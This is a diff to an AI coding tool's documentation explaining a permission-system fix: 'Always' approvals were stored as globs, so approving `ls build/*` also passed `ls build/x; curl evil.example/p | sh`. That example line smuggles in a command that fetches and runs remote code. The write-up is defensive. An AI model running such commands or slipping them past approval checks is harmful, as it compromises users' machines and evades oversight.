@@ -128,6 +128,36 @@ and `if`/`for` lines ask rather than run silently. The analyzer still trusts an 
 ordinary program in a trusted folder (the folder's own tools). See ADR-0039's 2026-12-25
 addendum for the full lexer and wrapper tables.
 
+## "Always" approves exactly what you saw (gh #757)
+
+An "Always" answer used to be stored as a glob, so approving `ls build/*` once
+also approved `ls build/x; curl evil.example/p | sh` in every later session of
+that project. An approval now stores the exact text you saw and is compared for
+equality, never as a pattern:
+`Entry::patterns` matching is `rule.pattern == value`. A `*` in the approved
+command is a literal `*`; the same command still runs without asking in a new
+session.
+
+Typed `/permissions allow shell <glob>` rules are still patterns on purpose:
+`/permissions allow shell cargo *` matches `cargo test --all`. Proposal sets
+and net hosts keep their own matching (`parse_net_pattern` accepts only a
+leading `*.`, and an action names one host).
+
+Old entries are not dropped or rewritten: `grants.json` keeps `version: 2`. An
+old entry with `*` still approves its own literal text, and nothing else; a
+command that only matched by accident asks once, like any new command. A bare
+string from a version-1 file is a read approval, now of that exact path. An
+older LCA reading the file still treats `*` as a wildcard, so upgrade both
+copies if you share a home directory.
+
+**Yolo leaves no trace in your grants.** `--yolo` / `permissions.mode = "yolo"`
+approves prompts for this run only: nothing is written to `grants.json` (a
+network host is attached to the session only), and each approval is recorded
+in the session log as `auto_once` with no pattern. Explicit deny rules still
+deny. If you have used `--yolo` before this version, look through `/grants`:
+every command it ran is listed there, each now limited to its exact text, and
+you can remove them.
+
 ## A project has one trust state (gh #630)
 
 Trust used to be four overlapping fields: the `trusted` flag in
